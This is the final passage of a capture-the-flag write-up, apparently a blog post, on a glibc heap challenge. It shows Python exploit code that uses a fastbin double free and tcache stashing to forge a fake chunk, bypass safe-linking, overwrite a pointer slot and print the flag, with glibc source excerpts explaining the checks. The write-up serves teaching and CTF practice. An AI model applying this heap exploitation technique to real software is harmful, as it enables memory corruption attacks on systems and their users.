+</span></span><span style="display:flex;"><span>indexes <span style="color:#f92672">=</span> [alloc(<span style="color:#e6db74">b</span><span style="color:#e6db74">&#39;A&#39;</span> <span style="color:#f92672">*</span> (<span style="color:#ae81ff">0x20</span> <span style="color:#f92672">-</span> <span style="color:#ae81ff">9</span>)) <span style="color:#66d9ef">for</span> _ <span style="color:#f92672">in</span> range(<span style="color:#ae81ff">7</span>)]
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># free backwards to avoid empty slots</span>
+</span></span><span style="display:flex;"><span>indexes<span style="color:#f92672">.</span>reverse()
+</span></span><span style="display:flex;"><span>[free(index) <span style="color:#66d9ef">for</span> index <span style="color:#f92672">in</span> indexes]
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>free(a)
+</span></span><span style="display:flex;"><span>free(b)
+</span></span><span style="display:flex;"><span>free(c)
+</span></span><span style="display:flex;"><span>free(b)
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># fastbin now looks like b -&gt; c -&gt; b</span>
+</span></span></code></pre></div><hr>
+<p>We are now able to insert an arbitrary <code>fd</code> pointer into a free bin, thus inserting
+a fake chunk. But in which list?</p>
+<p>We could target fastbin, but it requires fake chunk to have valid metadata,
+especially to pass this check in <code>malloc()</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-c" data-lang="c"><span style="display:flex;"><span><span style="color:#75715e"># malloc/malloc.c#L3618
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span><span style="color:#66d9ef">size_t</span> victim_idx <span style="color:#f92672">=</span> <span style="color:#a6e22e">fastbin_index</span> (<span style="color:#a6e22e">chunksize</span> (victim));
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">if</span> (<span style="color:#a6e22e">__builtin_expect</span> (victim_idx <span style="color:#f92672">!=</span> idx, <span style="color:#ae81ff">0</span>))
+</span></span><span style="display:flex;"><span>    <span style="color:#a6e22e">malloc_printerr</span> (<span style="color:#e6db74">&#34;malloc(): memory corruption (fast)&#34;</span>);
+</span></span></code></pre></div><p><em><a href="https://elixir.bootlin.com/glibc/glibc-2.32.9000/source/malloc/malloc.c#L3618">source code</a></em></p>
+<p>Instead, tcache poisoning seems to be a quick win as the only requirement is the chunk ptr to be aligned on a multiple of 16:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-c" data-lang="c"><span style="display:flex;"><span><span style="color:#75715e"># malloc/malloc.c#L3631
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">while</span> (tcache<span style="color:#f92672">-&gt;</span>counts[tc_idx] <span style="color:#f92672">&lt;</span> mp_.tcache_count
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&amp;&amp;</span> (tc_victim <span style="color:#f92672">=</span> <span style="color:#f92672">*</span>fb) <span style="color:#f92672">!=</span> NULL)
+</span></span><span style="display:flex;"><span>    {
+</span></span><span style="display:flex;"><span>      <span style="color:#66d9ef">if</span> (<span style="color:#a6e22e">__glibc_unlikely</span> (<span style="color:#a6e22e">misaligned_chunk</span> (tc_victim)))
+</span></span><span style="display:flex;"><span>	    <span style="color:#a6e22e">malloc_printerr</span> (<span style="color:#e6db74">&#34;malloc(): unaligned fastbin chunk detected 3&#34;</span>);
+</span></span><span style="display:flex;"><span>	}
+</span></span></code></pre></div><p><em><a href="https://elixir.bootlin.com/glibc/glibc-2.32.9000/source/malloc/malloc.c#L3631">source code</a></em></p>
+<h4 id="how-to-pivot-from-our-chunk-with-control-over-fd-pointer-in-fastbin-to-tcache-bin-">How to pivot from our chunk with control over <code>fd</code> pointer in fastbin to tcache bin ?</h4>
+<p>When requesting a chunk from <code>malloc()</code> and <code>malloc()</code> serves it from a fastbin, it also checks
+if it couldn&rsquo;t move other fastbin chunks of the same size to a tcache bin:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-c" data-lang="c"><span style="display:flex;"><span><span style="color:#75715e"># malloc/malloc.c#L3622
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e">#if USE_TCACHE
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>     <span style="color:#75715e">/* While we&#39;re here, if we see other chunks of the same size,
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e">	stash them in the tcache.  */</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">size_t</span> tc_idx <span style="color:#f92672">=</span> <span style="color:#a6e22e">csize2tidx</span> (nb); <span style="color:#75715e">// `nb` == requested size
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>    <span style="color:#66d9ef">if</span> (tcache <span style="color:#f92672">&amp;&amp;</span> tc_idx <span style="color:#f92672">&lt;</span> mp_.tcache_bins)
+</span></span><span style="display:flex;"><span>	  {
+</span></span><span style="display:flex;"><span>	  mchunkptr tc_victim;
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>	  <span style="color:#75715e">/* While bin not empty and tcache not full, copy chunks.  */</span>
+</span></span><span style="display:flex;"><span>	  <span style="color:#66d9ef">while</span> (tcache<span style="color:#f92672">-&gt;</span>counts[tc_idx] <span style="color:#f92672">&lt;</span> mp_.tcache_count
+</span></span><span style="display:flex;"><span>		 <span style="color:#f92672">&amp;&amp;</span> (tc_victim <span style="color:#f92672">=</span> <span style="color:#f92672">*</span>fb) <span style="color:#f92672">!=</span> NULL)
+</span></span><span style="display:flex;"><span>	    {
+</span></span><span style="display:flex;"><span>	      ...
+</span></span><span style="display:flex;"><span>		  <span style="color:#f92672">*</span>fb <span style="color:#f92672">=</span> <span style="color:#a6e22e">REVEAL_PTR</span> (tc_victim<span style="color:#f92672">-&gt;</span>fd);
+</span></span><span style="display:flex;"><span>	      <span style="color:#a6e22e">tcache_put</span> (tc_victim, tc_idx);
+</span></span><span style="display:flex;"><span>	    }
+</span></span><span style="display:flex;"><span>	}
+</span></span><span style="display:flex;"><span><span style="color:#75715e">#endif
+</span></span></span></code></pre></div><p><em><a href="https://elixir.bootlin.com/glibc/glibc-2.32.9000/source/malloc/malloc.c#L3622">source code</a></em></p>
+<p>We can use this optimization mechanism to move our duplicated chunk from fastbin to tcache bin:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-python" data-lang="python"><span style="display:flex;"><span>FLAG_LOCATION <span style="color:#f92672">=</span> heap_base <span style="color:#f92672">+</span> <span style="color:#ae81ff">0x330</span>
+</span></span><span style="display:flex;"><span>FAKE_CHUNK <span style="color:#f92672">=</span> FLAG_LOCATION <span style="color:#f92672">-</span> <span style="color:#ae81ff">0x20</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># fastbin state: B -&gt; C -&gt; B</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># empty tcache, so next `malloc()` will move fastbins to tcache</span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">for</span> _ <span style="color:#f92672">in</span> range(<span style="color:#ae81ff">7</span>):
+</span></span><span style="display:flex;"><span>	alloc(<span style="color:#e6db74">b</span><span style="color:#e6db74">&#39;X&#39;</span> <span style="color:#f92672">*</span> (<span style="color:#ae81ff">0x20</span> <span style="color:#f92672">-</span> <span style="color:#ae81ff">9</span>))
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>alloc(p64(FAKE_CHUNK <span style="color:#f92672">^</span> (heap_base <span style="color:#f92672">&gt;&gt;</span> <span style="color:#ae81ff">12</span>)))
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># fastbin state: empty</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># tcache state: B -&gt; C -&gt; FAKE_CHUNK</span>
+</span></span></code></pre></div><p>With this fake chunk overlapping with <code>storage</code>, we can overwrite slots pointers to put flag
+pointer at another offset than <code>0</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#75715e"># Chunk B</span>
+</span></span><span style="display:flex;"><span>alloc(<span style="color:#e6db74">b</span><span style="color:#e6db74">&#39;1&#39;</span> <span style="color:#f92672">*</span> (<span style="color:#ae81ff">0x20</span> <span style="color:#f92672">-</span> <span style="color:#ae81ff">9</span>))
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># Chunk C</span>
+</span></span><span style="display:flex;"><span>alloc(<span style="color:#e6db74">b</span><span style="color:#e6db74">&#39;2&#39;</span> <span style="color:#f92672">*</span> (<span style="color:#ae81ff">0x20</span> <span style="color:#f92672">-</span> <span style="color:#ae81ff">9</span>))
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># Fake chunk, override slot 14 with flag pointer</span>
+</span></span><span style="display:flex;"><span>alloc(p64(FLAG_LOCATION))
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>io<span style="color:#f92672">.</span>sendline(<span style="color:#e6db74">b</span><span style="color:#e6db74">&#39;2&#39;</span>)
+</span></span><span style="display:flex;"><span>io<span style="color:#f92672">.</span>sendlineafter(<span style="color:#e6db74">b</span><span style="color:#e6db74">&#39;Select the number you require.&#39;</span>, <span style="color:#e6db74">b</span><span style="color:#e6db74">&#39;14&#39;</span>)
+</span></span><span style="display:flex;"><span>print(io<span style="color:#f92672">.</span>clean())
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># ... srdnlen{my_heap_has_already_grown_this_large_1994ab0a77f8355a} ...</span>
+</span></span></code></pre></div><p>Many thanks to @zoop for this challenge !</p>
+<hr>
+
+</article>
+
+            </div>
+        </main>
+    </body></html>
